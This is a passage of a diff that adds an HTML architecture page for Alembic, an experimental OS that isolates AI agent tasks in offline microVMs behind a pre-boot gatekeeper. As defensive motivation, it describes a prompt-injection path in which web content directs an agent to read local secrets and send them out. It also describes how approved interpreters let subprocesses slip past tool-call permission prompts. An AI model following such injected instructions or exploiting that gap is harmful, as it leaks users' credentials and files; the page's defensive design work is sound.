@@ -1,0 +1,1548 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Alembic — Architecture and Design</title>
+  <meta name="description" content="Experimental capability-based workstation OS built on Linux, KVM, and Btrfs, with a Lean 4 verified admission gatekeeper, copy-on-write state branches, and Ed25519-signed A/B updates." />
+  <meta property="og:title" content="Alembic — Architecture and Design" />
+  <meta property="og:description" content="Architecture overview, Gatekeeper/CoW/A/B state models, proxy test cases, and technical glossary." />
+  <meta property="og:type" content="website" />
+  <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='8' fill='%230b0f17'/%3E%3Cpath d='M12 6h8M13.5 6v6.2L8.2 21.5A3 3 0 0 0 10.8 26h10.4a3 3 0 0 0 2.6-4.5L18.5 12.2V6' stroke='%2338bdf8' stroke-width='2.2' fill='none' stroke-linecap='round' stroke-linejoin='round'/%3E%3Cpath d='M10.2 20.5h11.6' stroke='%2334d399' stroke-width='2' stroke-linecap='round'/%3E%3C/svg%3E" />
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    :root, html[data-theme="dark"] {
+      --background: #090d14;
+      --content: #0e141f;
+      --card: #111825;
+      --border: #1e293b;
+      --foreground: #e5ecf6;
+      --muted-foreground: #94a3b8;
+      --primary: #38bdf8;
+      --primary-foreground: #082f49;
+      --success: #34d399;
+      --warning: #fbbf24;
+      --error: #f87171;
+      --chart-1: #38bdf8;
+      --chart-2: #a78bfa;
+      --chart-3: #34d399;
+      --chart-4: #fbbf24;
+    }
+    html[data-theme="light"] {
+      --background: #f8fafc;
+      --content: #f1f5f9;
+      --card: #ffffff;
+      --border: #cbd5e1;
+      --foreground: #0f172a;
+      --muted-foreground: #475569;
+      --primary: #0284c7;
+      --primary-foreground: #ffffff;
+      --success: #059669;
+      --warning: #b45309;
+      --error: #dc2626;
+      --chart-1: #0284c7;
+      --chart-2: #7c3aed;
+      --chart-3: #059669;
+      --chart-4: #b45309;
+    }
+    html { scroll-behavior: smooth; }
+    body { background: var(--background); color: var(--foreground); font-family: ui-sans-serif, system-ui, -apple-system, Segoe UI, Roboto, sans-serif; }
+    pre, code { font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace; }
+    .mode-tech { display: none; }
+    body.show-tech .mode-plain { display: none; }
+    body.show-tech .mode-tech { display: block; }
+    body.show-tech span.mode-tech, body.show-tech code.mode-tech { display: inline; }
+    span.mode-plain, code.mode-plain { display: inline; }
+    body.show-tech span.mode-plain, body.show-tech code.mode-plain { display: none; }
+    .page-panel { display: none; }
+    .page-panel.active { display: block; animation: fadeSlide 180ms ease-out; }
+    @keyframes fadeSlide {
+      from { opacity: 0; transform: translateY(4px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .pulse-block { border-color: color-mix(in srgb, var(--error) 65%, var(--border)); }
+    .tint-error { background: color-mix(in srgb, var(--error) 7%, var(--card)); border-color: color-mix(in srgb, var(--error) 36%, var(--border)); }
+    .tint-success { background: color-mix(in srgb, var(--success) 7%, var(--card)); border-color: color-mix(in srgb, var(--success) 36%, var(--border)); }
+    .tint-primary { background: color-mix(in srgb, var(--primary) 7%, var(--card)); border-color: color-mix(in srgb, var(--primary) 36%, var(--border)); }
+    .tint-warning { background: color-mix(in srgb, var(--warning) 7%, var(--card)); border-color: color-mix(in srgb, var(--warning) 36%, var(--border)); }
+    .nav-btn { border-left: 2px solid transparent; border-radius: 0 3px 3px 0; }
+    .nav-btn.active {
+      background: color-mix(in srgb, var(--primary) 9%, transparent);
+      color: var(--primary);
+      border-left-color: var(--primary);
+    }
+    .pill-btn.active {
+      background: var(--primary);
+      color: var(--primary-foreground);
+      border-color: var(--primary);
+    }
+    .interactive-card { transition: border-color 150ms ease, transform 150ms ease; }
+    .interactive-card:hover { border-color: color-mix(in srgb, var(--primary) 60%, var(--border)); }
+    .interactive-card.selected { border-color: var(--primary); background: color-mix(in srgb, var(--primary) 4%, var(--content)); }
+    .jargon-term {
+      display: inline; padding: 0 2px;
+      border-bottom: 1px dashed color-mix(in srgb, var(--primary) 75%, transparent);
+      color: inherit; font: inherit; background: transparent; cursor: pointer;
+      border-top: 0; border-left: 0; border-right: 0; border-radius: 1px;
+      transition: background 120ms ease, color 120ms ease;
+    }
+    .jargon-term:hover, .jargon-term:focus-visible {
+      background: color-mix(in srgb, var(--primary) 18%, transparent);
+      color: var(--primary); outline: none;
+    }
+    details.tricky-callout {
+      border: 1px solid color-mix(in srgb, var(--warning) 45%, var(--border));
+      background: color-mix(in srgb, var(--warning) 6%, var(--content));
+      border-radius: 0.25rem;
+    }
+    details.tricky-callout summary {
+      cursor: pointer; list-style: none; padding: 0.75rem 1rem;
+      font-weight: 600; font-size: 0.8125rem;
+      display: flex; align-items: center; justify-content: space-between; gap: 0.5rem;
+      color: var(--warning);
+    }
+    details.tricky-callout summary::-webkit-details-marker { display: none; }
+    details.tricky-callout .callout-chevron { transition: transform 150ms ease; }
+    details.tricky-callout[open] .callout-chevron { transform: rotate(90deg); }
+    details.tricky-callout .callout-body {
+      padding: 0.75rem 1rem 0.95rem 1rem; font-size: 0.8125rem; line-height: 1.55;
+      color: var(--muted-foreground);
+      border-top: 1px solid color-mix(in srgb, var(--warning) 22%, var(--border));
+    }
+    .svg-node { cursor: pointer; }
+    .svg-node:hover rect { stroke-width: 2; }
+    .svg-node.selected rect { stroke: var(--primary); stroke-width: 2; }
+    #jargon-backdrop { opacity: 0; pointer-events: none; transition: opacity 160ms ease; }
+    #jargon-backdrop.open { opacity: 1; pointer-events: auto; }
+    #jargon-drawer { transform: translateX(100%); transition: transform 200ms cubic-bezier(0.2, 0.8, 0.2, 1); }
+    #jargon-drawer.open { transform: translateX(0); }
+  </style>
+</head>
+<body class="antialiased m-0 p-0 min-h-screen">
+  <div id="app" class="max-w-6xl mx-auto px-4 sm:px-6 py-5 space-y-4">
+
+    <!-- Top Brand & Controls Header -->
+    <header class="border-b border-[var(--border)] pb-4 flex flex-col xl:flex-row xl:items-end xl:justify-between gap-3">
+      <div class="flex items-start gap-3 min-w-0">
+        <button onclick="goPage(0)" class="w-9 h-9 rounded flex items-center justify-center shrink-0 border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)] transition-colors" aria-label="Alembic home">
+          <svg width="24" height="24" viewBox="0 0 32 32" fill="none">
+            <path d="M12 6h8M13.5 6v6.2L8.2 21.5A3 3 0 0 0 10.8 26h10.4a3 3 0 0 0 2.6-4.5L18.5 12.2V6" stroke="var(--primary)" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"/>
+            <path d="M10.2 20.5h11.6" stroke="var(--success)" stroke-width="2" stroke-linecap="round"/>
+          </svg>
+        </button>
+        <div class="space-y-1 min-w-0">
+          <div class="flex flex-wrap items-center gap-2">
+            <span class="px-1.5 py-0.5 rounded-sm text-[11px] font-mono uppercase tracking-wide border border-[var(--border)] bg-[var(--card)] text-[var(--primary)]">Experimental OS Architecture</span>
+          </div>
+          <h1 class="text-xl sm:text-2xl font-bold tracking-tight">Alembic</h1>
+          <p class="text-xs sm:text-sm text-[var(--muted-foreground)]">
+            <span class="mode-plain">Capability-based workstation OS built on Linux, KVM, and Btrfs. Click any <button class="jargon-term" onclick="openJargon('tcb')">underlined term</button> for a short definition.</span>
+            <span class="mode-tech">Layer 0–3 stack: host-owned <code>HostPolicy</code>, Ed25519 A/B slots with pinned <code>ab-min-security-version</code>, cgroup v2 <code>init.scope</code>/<code>boxes</code>, Btrfs <code>squota</code>, 0-cap UID-65534 microVMs, <code>alembicctl</code>, and <code>oci-fetcher</code>.</span>
+          </p>
+        </div>
+      </div>
+
+      <div class="flex flex-wrap items-center gap-2 shrink-0 text-xs">
+        <button id="theme-toggle" onclick="toggleTheme()" class="px-2.5 py-1.5 rounded border border-[var(--border)] bg-[var(--content)] font-medium hover:border-[var(--primary)] transition-colors" aria-label="Toggle dark or light theme">Light</button>
+        <button onclick="goPage(11)" class="px-3 py-1.5 rounded border border-[var(--border)] bg-[var(--content)] font-semibold text-[var(--primary)] hover:border-[var(--primary)] transition-colors">Glossary (42)</button>
+        <a href="https://github.com/AdrianEdelen/alembic" target="_blank" rel="noopener noreferrer" class="px-3 py-1.5 rounded border border-[var(--border)] bg-[var(--content)] font-medium hover:border-[var(--primary)] transition-colors">GitHub &nearr;</a>
+        <div class="inline-flex rounded border border-[var(--border)] bg-[var(--content)] p-0.5 font-medium" role="group" aria-label="Explanation depth">
+          <button id="btn-plain" onclick="setDepth('plain')" class="px-2.5 py-1 rounded-md transition-colors bg-[var(--primary)] text-[var(--primary-foreground)]">Overview</button>
+          <button id="btn-tech" onclick="setDepth('tech')" class="px-2.5 py-1 rounded-md transition-colors text-[var(--muted-foreground)] hover:text-[var(--foreground)]">Implementation</button>
+        </div>
+      </div>
+    </header>
+
+    <!-- Mobile Nav -->
+    <nav class="lg:hidden flex gap-2 overflow-x-auto pb-1 text-xs" id="mobile-nav"></nav>
+
+    <!-- Main 2-Column Layout -->
+    <div class="grid grid-cols-1 lg:grid-cols-12 gap-6 items-start">
+      <aside class="hidden lg:flex lg:col-span-3 flex-col gap-0.5 border-r border-[var(--border)] pr-3 sticky top-4" id="desktop-nav"></aside>
+
+      <main class="lg:col-span-9 space-y-4 min-w-0">
+
+        <!-- ==================== PAGE 0: OVERVIEW & THE PROBLEM ==================== -->
+        <section id="page-0" class="page-panel active space-y-4">
+          <!-- Hero Pitch -->
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-2.5">
+
+            <div class="space-y-2.5">
+              <h2 class="text-xl sm:text-2xl font-bold tracking-tight">Overview</h2>
+              <p class="text-sm sm:text-base text-[var(--muted-foreground)] leading-relaxed mode-plain">
+                Standard desktop operating systems assume processes launched under a user account act on the user's behalf. Once an agent parses untrusted input, executes commands, and reads local files under that same UID, application-layer permission prompts cannot prevent chained data exfiltration or unintended disk mutation.
+              </p>
+              <p class="text-sm sm:text-base text-[var(--foreground)] leading-relaxed mode-plain">
+                Alembic is an experimental capability-based workstation OS built on unmodified Linux, KVM, and Btrfs. Untrusted and AI-assisted tasks execute in ephemeral, zero-NIC microVMs governed by host-owned sensitivity labels, a formally checked pre-boot admission gatekeeper, and copy-on-write state branches diffed from outside the VM before commit.
+              </p>
+              <p class="text-sm text-[var(--muted-foreground)] leading-relaxed mode-tech">
+                Capability-based workstation OS reusing stock Linux + KVM + Btrfs under a small pure-Rust Layer 1 core with Lean 4 policy and state models. Workloads run in zero-NIC, 0-cap <code>uid=65534</code> Cloud Hypervisor microVMs over <code>AF_VSOCK</code>, governed by host-owned <code>HostPolicy</code>, Ed25519-signed A/B updates with a pinned <code>ab-min-security-version</code> floor, and Btrfs CoW <code>squota</code> branches.
+              </p>
+            </div>
+            <div class="flex flex-wrap gap-2 pt-1 text-xs">
+              <button onclick="goPage(2)" class="px-4 py-2 rounded bg-[var(--primary)] text-[var(--primary-foreground)] font-semibold hover:opacity-90 transition-opacity">Model walkthrough</button>
+              <button onclick="goPage(3)" class="px-4 py-2 rounded border border-[var(--border)] bg-[var(--content)] font-semibold hover:border-[var(--primary)]">System map</button>
+              <button onclick="goPage(1)" class="px-4 py-2 rounded border border-[var(--border)] bg-[var(--content)] font-medium hover:border-[var(--primary)]">Comparisons</button>
+              <button onclick="goPage(11)" class="px-4 py-2 rounded border border-[var(--border)] bg-[var(--content)] font-medium text-[var(--primary)] hover:border-[var(--primary)]">Glossary (42)</button>
+            </div>
+          </div>
+
+          <!-- Traditional Shared Room vs Alembic One-Sentence Prompt -->
+          <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-2.5 flex flex-col justify-between">
+              <div class="space-y-3">
+                <div class="flex items-center justify-between gap-2">
+                  <div>
+                    <div class="text-xs font-semibold uppercase tracking-wide text-[var(--error)]">Standard OS</div>
+                    <h3 class="text-base font-semibold">Ambient authority (shared UID)</h3>
+                  </div>
+                  <span id="hijack-badge" class="text-xs px-2.5 py-1 rounded-sm border border-[var(--border)] text-[var(--muted-foreground)]">Shared UID</span>
+                </div>
+                <div id="shared-room" class="rounded-md border border-dashed border-[var(--border)] bg-[var(--background)] p-3.5 space-y-3">
+                  <div class="grid grid-cols-2 gap-2.5 text-xs">
+                    <div id="room-bank" class="rounded border border-[var(--border)] bg-[var(--card)] p-2.5">
+                      <div class="font-semibold">Bank session</div>
+                      <div class="text-[var(--muted-foreground)] mt-0.5">Credentials accessible</div>
+                    </div>
+                    <div id="room-photos" class="rounded border border-[var(--border)] bg-[var(--card)] p-2.5">
+                      <div class="font-semibold">Personal files</div>
+                      <div class="text-[var(--muted-foreground)] mt-0.5">Read/write in place</div>
+                    </div>
+                    <div id="room-web" class="rounded border border-[var(--border)] bg-[var(--card)] p-2.5">
+                      <div class="font-semibold">Outbound network</div>
+                      <div class="text-[var(--muted-foreground)] mt-0.5">Unrestricted egress</div>
+                    </div>
+                    <div id="room-ai" class="rounded border border-[var(--border)] bg-[var(--card)] p-2.5">
+                      <div class="font-semibold">Agent process</div>
+                      <div class="text-[var(--muted-foreground)] mt-0.5">Inherits user rights</div>
+                    </div>
+                  </div>
+                  <div id="hijack-story" class="hidden rounded p-3 text-xs border tint-error space-y-1">
+                    <div class="font-semibold text-[var(--error)]">Prompt injection exfiltration path</div>
+                    <p>While reading external web content, an agent ingests instructions directing it to read sensitive local data and transmit it outbound.</p>
+                    <p class="font-medium">Because credentials, files, and outbound networking share the same authority boundary, the transfer succeeds.</p>
+                  </div>
+                </div>
+                <div class="mode-tech rounded bg-[var(--content)] border border-[var(--border)] p-2.5 text-xs text-[var(--muted-foreground)]">
+                  Normal OSes grant every app <button class="jargon-term" onclick="openJargon('ambient-authority')">ambient authority</button>&mdash;one shared filesystem (<code>/</code>) and one shared network stack (<code>localhost</code> + internet).
+                </div>
+              </div>
+              <button id="btn-hijack" onclick="toggleHijack()" class="w-full py-2 px-3 rounded border text-xs font-semibold tint-error text-[var(--error)]">
+                Simulate prompt injection
+              </button>
+            </div>
+
+            <div class="bg-[var(--card)] border rounded-md p-4 space-y-2.5 flex flex-col justify-between tint-primary">
+              <div class="space-y-3">
+                <div class="flex items-center justify-between gap-2">
+                  <div>
+                    <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Alembic</div>
+                    <h3 class="text-base font-semibold">Isolated execution (capability-scoped)</h3>
+                  </div>
+                  <span class="text-xs px-2.5 py-1 rounded-sm border border-[var(--border)] bg-[var(--card)] font-medium">Per-task boundary</span>
+                </div>
+                <div class="rounded-md bg-[var(--card)] border border-[var(--border)] p-4 space-y-1.5">
+                  <div class="text-xs text-[var(--muted-foreground)] font-medium">Example multi-domain request:</div>
+                  <blockquote class="text-sm sm:text-base font-medium leading-snug">
+                    &ldquo;Check bank transactions, deduplicate photos, and look up Steam sales.&rdquo;
+                  </blockquote>
+                </div>
+                <div class="space-y-2 text-xs">
+                  <div class="rounded bg-[var(--card)] border border-[var(--border)] p-3">
+                    <div class="font-semibold text-[var(--primary)]">1. Task decomposition and isolation</div>
+                    <div class="text-[var(--muted-foreground)] mt-0.5 mode-plain">Sensitive data and unrestricted web access run in separate ephemeral microVMs with no shared memory or filesystem.</div>
+                    <div class="text-[var(--muted-foreground)] mt-0.5 mode-tech">Zero-NIC Cloud Hypervisor microVMs, <code>uid=65534</code>, 41/41 Linux caps dropped, explicit <code>AF_VSOCK</code> pipes only.</div>
+                  </div>
+                  <div class="rounded bg-[var(--card)] border border-[var(--border)] p-3">
+                    <div class="font-semibold text-[var(--primary)]">2. Pre-boot admission check</div>
+                    <div class="text-[var(--muted-foreground)] mt-0.5 mode-plain">Before any VM starts, the gatekeeper rejects plans that combine untrusted input, sensitive data, and unrestricted egress.</div>
+                    <div class="text-[var(--muted-foreground)] mt-0.5 mode-tech">Gatekeeper + <button class="jargon-term" onclick="openJargon('host-policy')">HostPolicy</button> backed by Lean 4 models and Rust-to-Lean differential tests.</div>
+                  </div>
+                  <div class="rounded bg-[var(--card)] border border-[var(--border)] p-3">
+                    <div class="font-semibold text-[var(--primary)]">3. Outside-in diff and commit</div>
+                    <div class="text-[var(--muted-foreground)] mt-0.5 mode-plain">Tasks write to a copy-on-write branch. After VM teardown, the host diffs base snapshot vs. branch for Keep or Discard.</div>
+                    <div class="text-[var(--muted-foreground)] mt-0.5 mode-tech">Instant <button class="jargon-term" onclick="openJargon('btrfs')">Btrfs CoW</button> branches, host-side <code>O_NOFOLLOW</code> diffs, and atomic <button class="jargon-term" onclick="openJargon('cas')">CAS</button> commits.</div>
+                  </div>
+                </div>
+              </div>
+              <button onclick="goPage(2)" class="w-full py-2 px-3 rounded text-xs font-semibold bg-[var(--primary)] text-[var(--primary-foreground)]">
+                Open model walkthrough
+              </button>
+            </div>
+          </div>
+
+          <!-- 3 Core Problems + Honest Status -->
+          <div class="grid grid-cols-1 md:grid-cols-3 gap-3 text-xs">
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-1.5">
+              <div class="font-semibold uppercase tracking-wide text-[var(--error)]">1. Ambient authority</div>
+              <div class="text-sm font-bold">Shared user-level permissions</div>
+              <p class="text-[var(--muted-foreground)] leading-relaxed">A process parsing untrusted HTML or documents runs with the user's access to <code>~/.ssh</code>, browser cookies, and outbound sockets.</p>
+            </div>
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-1.5">
+              <div class="font-semibold uppercase tracking-wide text-[var(--error)]">2. Command-level approvals</div>
+              <div class="text-sm font-bold">Blind to transitive dataflow</div>
+              <p class="text-[var(--muted-foreground)] leading-relaxed">Permission prompts only check top-level commands. Once you approve <code>python</code> or <code>bash</code>, subprocesses silently chain reads into data theft.</p>
+            </div>
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-1.5">
+              <div class="font-semibold uppercase tracking-wide text-[var(--error)]">3. In-place disk mutation</div>
+              <div class="text-sm font-bold">No transactional rollback</div>
+              <p class="text-[var(--muted-foreground)] leading-relaxed">Agents mutate real files, configs, and databases in place. Revert misses untracked dotfiles and lingering background processes.</p>
+            </div>
+          </div>
+
+          <div class="grid grid-cols-1 md:grid-cols-2 gap-4 text-xs">
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 sm:p-5 space-y-2">
+              <div class="text-sm font-bold text-[var(--success)]">Implemented in the current prototype</div>
+              <ul class="space-y-1.5 text-[var(--muted-foreground)] list-disc pl-4 leading-relaxed">
+                <li>Bootable pure-Rust OS in QEMU/KVM (zero systemd, zero shell <code>/init</code>).</li>
+                <li>Gatekeeper policy model in <button class="jargon-term" onclick="openJargon('lean4')">Lean 4</button> with differential tests against the Rust implementation.</li>
+                <li>Zero-NIC, 0-cap <code>uid=65534</code> microVMs with active CPU/RAM/disk quotas.</li>
+                <li><button class="jargon-term" onclick="openJargon('btrfs')">Btrfs</button> snapshots, outside-in diff, taint-preserving Keep/Discard &amp; rewind.</li>
+                <li>Ed25519-signed A/B OS update and rollback flow tested in QEMU.</li>
+                <li>Early prototypes: <code>alembicctl</code> CLI &amp; isolated <button class="jargon-term" onclick="openJargon('oci')">OCI</button> Fetcher Box.</li>
+              </ul>
+            </div>
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 sm:p-5 space-y-2">
+              <div class="text-sm font-bold text-[var(--warning)]">Not built yet</div>
+              <ul class="space-y-1.5 text-[var(--muted-foreground)] list-disc pl-4 leading-relaxed">
+                <li><strong>No desktop GUI yet</strong> (Wayland, GPU, audio, browser)&mdash;kept headless on purpose until the core floor is solid.</li>
+                <li><strong>Real HTTPS app pulls:</strong> The OCI Fetcher prototype speaks local HTTP only; needs audited TLS/tar crates for GitHub/Docker Hub.</li>
+                <li><strong>Open engineering items:</strong> Merging the two JSON metadata stores into one atomic store, modeling newer branch/rollback transitions in Lean, moving VM launch out of <code>alembicctl</code>, and hardware <button class="jargon-term" onclick="openJargon('tpm')">TPM</button> anti-rollback.</li>
+                <li><strong>Maturity:</strong> Early headless research prototype, not intended for daily use.</li>
+              </ul>
+            </div>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 1: WHY NOT ALLOW ONCE & EXISTING TOOLS ==================== -->
+        <section id="page-1" class="page-panel space-y-4">
+          <!-- Claude Code Allow Once / Allow Always Interactive Comparison -->
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div>
+                <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Comparison</div>
+                <h2 class="text-lg font-bold">Agent permission prompts</h2>
+                <p class="text-xs text-[var(--muted-foreground)] mt-0.5">
+                  <span class="mode-plain">Tool-call approval prompts (such as Claude Code &ldquo;Allow Once / Allow Always&rdquo;) run inside the user account. Alembic enforces isolation below the process layer so limits hold after approval.</span>
+                  <span class="mode-tech">Tool-call prompts gate command strings inside ambient host UID authority; Alembic enforces static dataflow invariants (<code>Gatekeeper.lean</code>), zero-NIC microVM walls, and Btrfs CoW transaction boundaries.</span>
+                </p>
+              </div>
+              <span class="px-2 py-0.5 rounded-sm text-xs font-semibold bg-[var(--content)] border border-[var(--border)] text-[var(--primary)]">4 dimensions</span>
+            </div>
+            <div class="flex flex-wrap gap-2 text-xs" id="prompt-cmp-tabs"></div>
+            <div id="prompt-cmp-detail" class="grid grid-cols-1 md:grid-cols-2 gap-3 text-sm"></div>
+          </div>
+
+          <!-- 5-Way Existing Tools Grid -->
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div>
+              <h3 class="text-base font-bold">Existing systems</h3>
+              <p class="text-xs text-[var(--muted-foreground)]">How Alembic relates to existing OS, sandbox, and guardrail approaches.</p>
+            </div>
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3.5 text-xs">
+              <div id="cmp-normal" class="bg-[var(--content)] border border-[var(--border)] rounded-md p-4 space-y-2.5 transition-all">
+                <div class="flex items-start justify-between gap-2">
+                  <div>
+                    <div class="font-semibold uppercase tracking-wide" style="color: var(--chart-1);">1. General-purpose OSes</div>
+                    <h4 class="text-sm font-bold mt-0.5">Windows / macOS / standard Linux</h4>
+                  </div>
+                </div>
+                <div class="rounded border p-2.5 tint-success"><strong class="text-[var(--success)]">Provides:</strong> Huge app ecosystem and familiar UX.</div>
+                <div class="rounded border p-2.5 tint-error"><strong class="text-[var(--error)]">Gap:</strong> Everything shares one room (files, passwords, internet), apps leave hidden junk behind, and there is no guaranteed &ldquo;Undo Everything.&rdquo;</div>
+              </div>
+
+              <div id="cmp-qubes" class="bg-[var(--content)] border border-[var(--border)] rounded-md p-4 space-y-2.5 transition-all">
+                <div class="flex items-start justify-between gap-2">
+                  <div>
+                    <div class="font-semibold uppercase tracking-wide" style="color: var(--chart-2);">2. Compartmentalized OSes</div>
+                    <h4 class="text-sm font-bold mt-0.5">Qubes OS / Spectrum OS / Silverblue</h4>
+                  </div>
+                </div>
+                <div class="rounded border p-2.5 tint-success"><strong class="text-[var(--success)]">Provides:</strong> Strong hardware-isolated microVMs and locked read-only blueprints.</div>
+                <div class="rounded border p-2.5 tint-error"><strong class="text-[var(--error)]">Gap:</strong> Built for manual window juggling&mdash;no automatic privacy Gatekeeper before launch, and no &ldquo;temporary draft &rarr; Keep / Undo&rdquo; loop for AI tasks.</div>
+              </div>
+
+              <div id="cmp-sandbox" class="bg-[var(--content)] border border-[var(--border)] rounded-md p-4 space-y-2.5 transition-all">
+                <div class="flex items-start justify-between gap-2">
+                  <div>
+                    <div class="font-semibold uppercase tracking-wide" style="color: var(--chart-3);">3. Container / cloud sandboxes</div>
+                    <h4 class="text-sm font-bold mt-0.5">Docker / E2B / Cloud Sandboxes</h4>
+                  </div>
+                </div>
+                <div class="rounded border p-2.5 tint-success"><strong class="text-[var(--success)]">Provides:</strong> Fast throwaway boxes for safely running untrusted code.</div>
+                <div class="rounded border p-2.5 tint-error"><strong class="text-[var(--error)]">Gap:</strong> Dev tools, not a unified personal OS&mdash;they don't protect personal folders, manage read-only account connectors, or give unbreakable A/B OS updates.</div>
+              </div>
+
+              <div id="cmp-camel" class="bg-[var(--content)] border border-[var(--border)] rounded-md p-4 space-y-2.5 transition-all">
+                <div class="flex items-start justify-between gap-2">
+                  <div>
+                    <div class="font-semibold uppercase tracking-wide" style="color: var(--chart-4);">4. Application-layer guardrails</div>
+                    <h4 class="text-sm font-bold mt-0.5">Prompt Rules / CaMeL</h4>
+                  </div>
+                </div>
+                <div class="rounded border p-2.5 tint-success"><strong class="text-[var(--success)]">Provides:</strong> Smart separation between AI planning and untrusted outside data.</div>
+                <div class="rounded border p-2.5 tint-error"><strong class="text-[var(--error)]">Gap:</strong> Lives only inside app code, not at the OS floor&mdash;Alembic gives ideas like these real hardware-enforced offline rooms and instant folder rollback.</div>
+              </div>
+
+              <div id="cmp-prompts" class="bg-[var(--content)] border border-[var(--border)] rounded-md p-4 space-y-2.5 transition-all md:col-span-2">
+                <div class="font-semibold uppercase tracking-wide text-[var(--primary)]">5. Tool-call permission prompts</div>
+                <h4 class="text-sm font-bold">Coding agent &ldquo;Allow Once / Allow Always&rdquo;</h4>
+                <div class="grid grid-cols-1 md:grid-cols-2 gap-2">
+                  <div class="rounded border p-2.5 tint-success"><strong class="text-[var(--success)]">Provides:</strong> Quick, readable check right before a tool or shell command executes.</div>
+                  <div class="rounded border p-2.5 tint-error"><strong class="text-[var(--error)]">Gap:</strong> Runs inside your host UID. Approving an interpreter or network tool allows chained read&rarr;exfil subprocesses silently, and edits mutate live disk without CoW rollback.</div>
+                </div>
+              </div>
+            </div>
+
+            <div class="rounded-md border p-4 tint-primary space-y-2.5 text-xs">
+              <p class="leading-relaxed">
+                <strong>Summary:</strong> Alembic combines four existing mechanisms—immutable base images, VM isolation, copy-on-write staging with host-side diffs, and a static anti-exfiltration gatekeeper—under one policy boundary.
+              </p>
+              <div class="flex flex-wrap items-center gap-2">
+                <span class="text-[var(--muted-foreground)]">Highlight:</span>
+                <button onclick="highlightCompare('normal')" class="px-2.5 py-1 rounded-sm border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">General-purpose</button>
+                <button onclick="highlightCompare('qubes')" class="px-2.5 py-1 rounded-sm border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">Compartmentalized</button>
+                <button onclick="highlightCompare('sandbox')" class="px-2.5 py-1 rounded-sm border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">Sandboxes</button>
+                <button onclick="highlightCompare('camel')" class="px-2.5 py-1 rounded-sm border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">App guardrails</button>
+                <button onclick="highlightCompare('prompts')" class="px-2.5 py-1 rounded-sm border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">Permission prompts</button>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 2: RULES, DISPOSABLE ROOMS & CONNECTORS (PLAIN-ENGLISH VISUAL TOUR) ==================== -->
+        <section id="page-2" class="page-panel space-y-4">
+          <!-- Sub-tour 1: Privacy Labels Board -->
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div>
+              <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Section 1 of 5</div>
+              <h2 class="text-lg font-bold">Sensitivity labels and host-owned policy</h2>
+              <p class="text-xs text-[var(--muted-foreground)] mt-0.5">Labels are persisted by Layer 1 and modified only by the operator. Untrusted callers reference volumes by name and cannot alter their labels.</p>
+            </div>
+            <div class="grid grid-cols-1 lg:grid-cols-12 gap-4 items-start">
+              <div class="lg:col-span-7 space-y-2.5 text-xs">
+                <div class="rounded border border-[var(--border)] bg-[var(--content)] p-3 flex flex-wrap items-center justify-between gap-2">
+                  <div>
+                    <div class="text-sm font-semibold">Bank Account</div>
+                    <div class="text-[var(--muted-foreground)] mode-plain">Transactions &amp; account balances</div>
+                    <div class="text-[var(--muted-foreground)] font-mono mode-tech">sensitivity: Sensitive · exclusive lock</div>
+                  </div>
+                  <span class="font-semibold px-2.5 py-1 rounded-sm border tint-error text-[var(--error)]">Private · Locked</span>
+                </div>
+                <div class="rounded border border-[var(--border)] bg-[var(--content)] p-3 flex flex-wrap items-center justify-between gap-2">
+                  <div>
+                    <div class="text-sm font-semibold">Passwords</div>
+                    <div class="text-[var(--muted-foreground)] mode-plain">Logins &amp; secret keys</div>
+                    <div class="text-[var(--muted-foreground)] font-mono mode-tech">sensitivity: Sensitive · RAM-only Secret Broker</div>
+                  </div>
+                  <span class="font-semibold px-2.5 py-1 rounded-sm border tint-error text-[var(--error)]">Private · Locked</span>
+                </div>
+                <div class="rounded border border-[var(--border)] bg-[var(--content)] p-3 flex flex-wrap items-center justify-between gap-2">
+                  <div>
+                    <div class="text-sm font-semibold">Photos</div>
+                    <div class="text-[var(--muted-foreground)] mode-plain">Private by default (you can toggle if sharing a public album)</div>
+                    <div class="text-[var(--muted-foreground)] font-mono mode-tech">sensitivity: <span id="tag-photos">Sensitive</span> · branchable CoW volume</div>
+                  </div>
+                  <button id="toggle-photos" onclick="toggleLabel('photos')" class="font-semibold px-3 py-1 rounded-sm border transition-colors"></button>
+                </div>
+                <div class="rounded border border-[var(--border)] bg-[var(--content)] p-3 flex flex-wrap items-center justify-between gap-2">
+                  <div>
+                    <div class="text-sm font-semibold">Steam Store</div>
+                    <div class="text-[var(--muted-foreground)] mode-plain">Public game store &amp; sale prices</div>
